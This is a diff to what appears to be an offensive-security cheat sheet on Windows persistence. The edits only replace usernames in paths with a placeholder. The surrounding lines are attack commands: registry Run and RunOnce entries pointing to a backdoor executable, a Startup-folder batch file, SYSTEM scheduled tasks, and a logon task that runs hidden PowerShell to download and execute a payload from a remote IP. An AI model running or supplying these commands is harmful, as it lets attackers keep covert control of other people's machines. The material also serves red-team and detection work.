@@ -187,16 +187,16 @@ Create a `REG_SZ` value in the `Run` key within `HKCU\Software\Microsoft\Windows
 
 ```powershell
 Value name:  Backdoor
-Value data:  C:\Users\Rasta\AppData\Local\Temp\backdoor.exe
+Value data:  C:\Users\<USER>\AppData\Local\Temp\backdoor.exe
 ```
 
 * Using the command line
 
 ```powershell
-reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Run" /v Evil /t REG_SZ /d "C:\Users\user\backdoor.exe"
-reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\RunOnce" /v Evil /t REG_SZ /d "C:\Users\user\backdoor.exe"
-reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\RunServices" /v Evil /t REG_SZ /d "C:\Users\user\backdoor.exe"
-reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\RunServicesOnce" /v Evil /t REG_SZ /d "C:\Users\user\backdoor.exe"
+reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Run" /v Evil /t REG_SZ /d "C:\Users\<USER>\backdoor.exe"
+reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\RunOnce" /v Evil /t REG_SZ /d "C:\Users\<USER>\backdoor.exe"
+reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\RunServices" /v Evil /t REG_SZ /d "C:\Users\<USER>\backdoor.exe"
+reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\RunServicesOnce" /v Evil /t REG_SZ /d "C:\Users\<USER>\backdoor.exe"
 ```
 
 * Using [mandiant/SharPersist](https://github.com/mandiant/SharPersist)
@@ -257,8 +257,8 @@ This technique applies only to the user registry hive (HKCU). It does not impact
 Create a batch script in the user startup folder: `%AppData%`
 
 ```powershell
-PS C:\> gc C:\Users\Username\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\backdoor.bat
-start /b C:\Users\Username\AppData\Local\Temp\backdoor.exe
+PS C:\> gc C:\Users\<USER>\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\backdoor.bat
+start /b C:\Users\<USER>\AppData\Local\Temp\backdoor.exe
 ```
 
 Using SharPersist
@@ -288,7 +288,7 @@ SCHTASKS /Change /tn "\Microsoft\Windows\PLA\Server Manager Performance Monitor"
 * Using Powershell
 
 ```powershell
-PS C:\> $A = New-ScheduledTaskAction -Execute "cmd.exe" -Argument "/c C:\Users\Rasta\AppData\Local\Temp\backdoor.exe"
+PS C:\> $A = New-ScheduledTaskAction -Execute "cmd.exe" -Argument "/c C:\Users\<USER>\AppData\Local\Temp\backdoor.exe"
 PS C:\> $T = New-ScheduledTaskTrigger -AtLogOn -User "Rasta"
 PS C:\> $P = New-ScheduledTaskPrincipal "Rasta"
 PS C:\> $S = New-ScheduledTaskSettingsSet
@@ -505,7 +505,7 @@ Register-ScheduledTask "Backdoor" -InputObject $D
 # Native schtasks
 schtasks /create /sc minute /mo 1 /tn "eviltask" /tr C:\tools\shell.cmd /ru "SYSTEM"
 schtasks /create /sc minute /mo 1 /tn "eviltask" /tr calc /ru "SYSTEM" /s dc-mantvydas /u user /p password
-schtasks /Create /RU "NT AUTHORITY\SYSTEM" /tn [TaskName] /tr "regsvr32.exe -s \"C:\Users\*\AppData\Local\Temp\[payload].dll\"" /SC ONCE /Z /ST [Time] /ET [Time]
+schtasks /Create /RU "NT AUTHORITY\SYSTEM" /tn [TaskName] /tr "regsvr32.exe -s \"C:\Users\<USER>\AppData\Local\Temp\[payload].dll\"" /SC ONCE /Z /ST [Time] /ET [Time]
 
 ##(X86) - On User Login
 schtasks /create /tn OfficeUpdaterA /tr "c:\windows\system32\WindowsPowerShell\v1.0\powershell.exe -WindowStyle hidden -NoLogo -NonInteractive -ep bypass -nop -c 'IEX ((new-object net.webclient).downloadstring(''http://192.168.95.195:8080/kBBldxiub6'''))'" /sc onlogon /ru System
